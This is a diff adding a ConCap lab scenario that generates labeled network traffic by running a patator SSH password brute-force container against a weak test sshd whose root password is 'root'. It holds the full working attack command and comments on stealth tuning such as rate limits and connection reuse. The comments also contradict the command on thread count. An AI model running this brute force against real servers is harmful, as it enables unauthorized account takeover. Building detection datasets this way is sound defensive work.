@@ -1,0 +1,62 @@
+type: single-target
+# SSH brute-force with patator (gh0s7/patator is Alpine/musl and ships WITHOUT paramiko,
+# so we install the prebuilt musl package at runtime via `apk add py3-paramiko` -- `pip install
+# paramiko` does NOT work on this image because it would have to compile cryptography/cffi from
+# source without the needed toolchain). patator lives at /patator/patator.py and is run as a
+# python module. The tiny inline wordlist contains the target's real password ("root"), and
+# `-x quit:code=0` makes patator stop and exit 0 the moment it succeeds -> ConCap marks the
+# scenario successful and runs flow extraction (no `partial-` artifacts).
+attacker:
+  name: patator
+  image: gh0s7/patator:latest
+  # Wordlist knobs (in the awk below): N = number of password guesses generated; K = which line
+  # holds the real password ("root"), so the tool cracks at attempt K. Set K > N to never crack.
+  atkCommand: >-
+    apk add --no-cache py3-paramiko &&
+    awk -v n=50 -v k=20 'BEGIN{for(i=1;i<=n;i++){if(i==k)print "root";else printf "pw%06d\n",i}}' > /tmp/wl.txt &&
+    python3 /patator/patator.py ssh_login host=$TARGET_IP port=22 user=root
+    password=FILE0 0=/tmp/wl.txt persistent=0 
+    -x ignore:mesg='Authentication failed.' -x quit:code=0
+    --threads 4 --rate-limit 0
+  # atkTime omitted on purpose: the command self-terminates (quit:code=0 on success, or the short
+  # wordlist finishes) and exits 0. If you use a LARGE wordlist, add e.g. `atkTime: 300s` -- but
+  # note ConCap prepends `timeout <atkTime>` which only binds the first command in the `&&` chain;
+  # for a hard cap on the brute force itself, wrap the whole command in `sh -c "..."`.
+  #
+  # ---- TUNING KNOBS (documented; not applied here) ----
+  #   Concurrency / threads: `--threads N` (default 10; we use 1 for clean/reproducible flows).
+  #   Fully sequential (one attempt at a time): `--threads 1` (current).
+  #   Connection reuse / persistence: `persistent=1` reuses ONE SSH connection for many guesses (up
+  #     to the server's MaxAuthTries) instead of a fresh TCP connection per guess -- this collapses
+  #     the flow count and shifts the signature toward many auth exchanges on few connections. We use
+  #     `persistent=0` (fresh connection each guess) as the default fingerprint.
+  #   Inter-attempt delay / timing (stealth): `--rate-limit SECONDS` = pause between tries per thread;
+  #     `--max-retries N`, `--timeout SECONDS` bound each attempt.
+  cpuRequest: 300m
+  memRequest: 512Mi
+target:
+  name: sshd
+  image: rastasheep/ubuntu-sshd:18.04   # OpenSSH on port 22; root password is "root"
+  cpuRequest: 200m
+  memRequest: 256Mi
+  startupProbe:
+    tcpSocket:
+      port: 22
+    initialDelaySeconds: 3
+    periodSeconds: 3
+    failureThreshold: 20
+network:
+  bandwidth: 100mbit
+  queueSize: 100ms
+  limit: 10000
+  delay: 0ms
+  jitter: 0ms
+  distribution: normal
+  loss: 0%
+  corrupt: 0%
+  duplicate: 0%
+  seed: "0"
+labels:
+  label: 1
+  category: "brute-force"
+  subcategory: "ssh-patator"
